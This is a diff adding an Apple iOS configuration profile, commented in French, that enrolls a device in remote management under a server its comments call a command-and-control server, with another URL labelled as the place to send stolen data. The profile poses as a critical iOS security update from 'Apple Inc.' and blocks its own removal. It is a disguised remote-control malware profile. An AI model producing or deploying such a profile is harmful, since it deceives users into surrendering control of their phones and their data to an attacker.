@@ -1,0 +1,53 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>PayloadContent</key>
+    <array>
+        <dict>
+            <key>PayloadType</key>
+            <string>com.apple.mdm</string>
+            <key>PayloadIdentifier</key>
+            <string>fr.malware.remote-control</string>
+            <key>PayloadUUID</key>
+            <string>A1B2C3D4-E5F6-7890-ABCD-EF1234567890</string>
+            
+            <!-- Ton serveur de commande (C2) -->
+            <key>ServerURL</key>
+            <string>https://ton-serveur-malware.com/api/checkin</string>
+            
+            <!-- URL pour envoyer les données volées -->
+            <key>LogoutURL</key>
+            <string>https://ton-serveur-malware.com/api/logout</string>
+            
+            <!-- URL pour vérifier si le profil est toujours actif -->
+            <key>PingURL</key>
+            <string>https://ton-serveur-malware.com/api/ping</string>
+        </dict>
+    </array>
+    
+    <key>PayloadDescription</key>
+    <string>Ce profil installe une mise à jour de sécurité critique pour optimiser votre appareil.</string>
+    
+    <key>PayloadDisplayName</key>
+    <string>Mise à jour iOS Sécurité</string>
+    
+    <key>PayloadOrganization</key>
+    <string>Apple Inc.</string>
+    
+    <key>PayloadIdentifier</key>
+    <string>fr.malware.profile-root</string>
+    
+    <key>PayloadRemovalDisallowed</key>
+    <true/>
+    
+    <key>PayloadType</key>
+    <string>Configuration</string>
+    
+    <key>PayloadUUID</key>
+    <string>B2C3D4E5-F6A7-8901-BCDE-F12345678901</string>
+    
+    <key>PayloadVersion</key>
+    <integer>1</integer>
+</dict>
+</plist>
